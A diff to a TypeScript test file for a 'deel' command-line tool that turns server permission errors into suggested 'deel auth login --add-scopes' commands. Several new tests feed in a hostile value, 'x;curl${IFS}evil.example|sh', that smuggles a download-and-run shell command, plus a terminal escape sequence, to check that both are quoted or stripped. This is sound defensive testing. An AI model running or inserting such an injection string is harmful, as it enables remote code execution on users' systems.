@@ -53,7 +53,7 @@ const err = (statusCode: number, code?: string, message?: string): ToolResult =>
 // A fake AppClient answering each call from a queue, recording the tool, arguments and retry flag.
 function scripted(...results: ToolResult[]) {
   const calls: Array<{ tool: string; args: Record<string, unknown>; retryable: boolean }> = [];
-  const client: AppClient = { call: async (tool, args, { retryable }) => (calls.push({ tool, args, retryable }), results.shift() ?? assert.fail(`unexpected ${tool}`)) };
+  const client: AppClient = { keepsScopes: true, scopesKnown: true, call: async (tool, args, { retryable }) => (calls.push({ tool, args, retryable }), results.shift() ?? assert.fail(`unexpected ${tool}`)) };
   return { client, calls };
 }
 
@@ -168,9 +168,30 @@ test("the server's error codes map to CLI errors with a next step", () => {
   assert.equal(notFound.code, "app.action_not_found");
   assert.match(notFound.message, /"nope"/);
   assert.match(notFound.next ?? "", /deel app search/);
-  assert.match(mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a:write", "b:write"] }).next ?? "", /--scopes a:write,b:write/);
-  assert.match(mapped(403, "INSUFFICIENT_SCOPES").next ?? "", /--scopes <scope>/);
-  assert.match(mapped(403, "INSUFFICIENT_SCOPES", {}, "x needs one of these scopes: a:read, b:read").next ?? "", /--scopes a:read,b:read/);
+  assert.match(mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a:write", "b:write"], keepsScopes: true, scopesKnown: true }).next ?? "", /--add-scopes a:write,b:write/);
+  assert.match(mapped(403, "INSUFFICIENT_SCOPES", { keepsScopes: true, scopesKnown: true }).next ?? "", /--add-scopes <scope>/);
+  assert.match(mapped(403, "INSUFFICIENT_SCOPES", { keepsScopes: true, scopesKnown: true }, "x needs one of these scopes: a:read, b:read").next ?? "", /--add-scopes a:read,b:read/);
+  // A scope name from the server is quoted in the command and shown as printable text in the prose.
+  const hostile = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["x;curl${IFS}evil.example|sh"], keepsScopes: true, scopesKnown: true }).next ?? "";
+  // The quoted command is the last thing in the text, not wrapped in another pair of quotes.
+  assert.ok(hostile.endsWith("run: deel auth login --add-scopes 'x;curl${IFS}evil.example|sh'"), hostile);
+  const hostileUnknown = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["x;curl${IFS}evil.example|sh"], keepsScopes: true, scopesKnown: false }).next ?? "";
+  assert.ok(hostileUnknown.endsWith("run: deel auth login --add-scopes 'x;curl${IFS}evil.example|sh'"), hostileUnknown);
+  const action = mapped(400, "INVALID_ARGUMENTS", { action: "x;curl${IFS}evil.example|sh" }).next ?? "";
+  assert.ok(action.endsWith("deel app describe 'x;curl${IFS}evil.example|sh'"), action);
+  const prose = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a\u001b]0;pwned\u0007:read"] }).next ?? "";
+  assert.doesNotMatch(prose, /[\u0000-\u0008\u000b-\u001f]/);
+  // A stored login whose scopes can't be read is still extended by --add-scopes, but the next step does not promise they stay.
+  const opaque = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a:write"], keepsScopes: true, scopesKnown: false }).next ?? "";
+  assert.match(opaque, /--add-scopes a:write/);
+  assert.match(opaque, /can't be read here/);
+  assert.doesNotMatch(opaque, /stay/);
+  // A token from DEEL_TOKEN or stdin is not extended by --add-scopes.
+  for (const context of [{ scopes: ["a:write"] }, { scopes: ["a:write"], keepsScopes: false }, {}]) {
+    const next = mapped(403, "INSUFFICIENT_SCOPES", context).next ?? "";
+    assert.doesNotMatch(next, /--add-scopes|stay/);
+    assert.match(next, /--scopes <scopes>/);
+  }
   assert.match(mapped(400, "INVALID_ARGUMENTS", { action: "x" }).next ?? "", /deel app describe x/);
   assert.equal(mapped(400, "INVALID_ARGUMENTS").next, undefined);
   assert.equal(mapped(400, "WRONG_ACTION_KIND").code, "app.wrong_kind");
@@ -334,8 +355,25 @@ test("WRONG_ACTION_KIND retries once with the other tool", async () => {
   assert.deepEqual(calls.map((call) => [call.tool, call.retryable]), [[APP_TOOL.runRead, true], [APP_TOOL.runWrite, false]]);
 });
 
+test("search and get carry the flags that name the login into the missing-scope command", async () => {
+  const where = ["--env prod", "--base-url https://api.example.test/rest"];
+  const denied = () => err(403, "INSUFFICIENT_SCOPES", "get needs one of these scopes: widgets:read");
+  const expected = "run: deel auth login --env prod --base-url https://api.example.test/rest --add-scopes widgets:read";
+  const search = scripted(denied());
+  search.client.where = where;
+  await assert.rejects(() => searchActions(search.client, "widgets"), (error: CliError) => error.code === "auth.insufficient_scope" && (error.next ?? "").endsWith(expected));
+  const get = scripted(denied());
+  get.client.where = where;
+  await assert.rejects(() => getAction(get.client, "list_widgets"), (error: CliError) => error.code === "auth.insufficient_scope" && (error.next ?? "").endsWith(expected));
+  // Without the flags the command is the bare one.
+  await assert.rejects(() => getAction(scripted(denied()).client, "list_widgets"), (error: CliError) => (error.next ?? "").endsWith("run: deel auth login --add-scopes widgets:read"));
+});
+
 test("a failed run carries the action's scopes into the next step", async () => {
-  await assert.rejects(() => runAction(scripted(err(403, "INSUFFICIENT_SCOPES")).client, APPROVE, {}), (error: CliError) => error.code === "auth.insufficient_scope" && /widgets:write/.test(error.next ?? ""));
+  const unreadable = scripted(err(403, "INSUFFICIENT_SCOPES"));
+  unreadable.client.scopesKnown = false;
+  await assert.rejects(() => runAction(unreadable.client, APPROVE, {}), (error: CliError) => /--add-scopes widgets:write/.test(error.next ?? "") && !/stay/.test(error.next ?? ""));
+  await assert.rejects(() => runAction(scripted(err(403, "INSUFFICIENT_SCOPES")).client, APPROVE, {}), (error: CliError) => error.code === "auth.insufficient_scope" && /deel auth login --add-scopes widgets:write/.test(error.next ?? ""));
   await assert.rejects(() => runAction(scripted(err(504, "UPSTREAM_TIMEOUT")).client, APPROVE, {}), (error: CliError) => error.code === "app.outcome_unknown");
 });
 
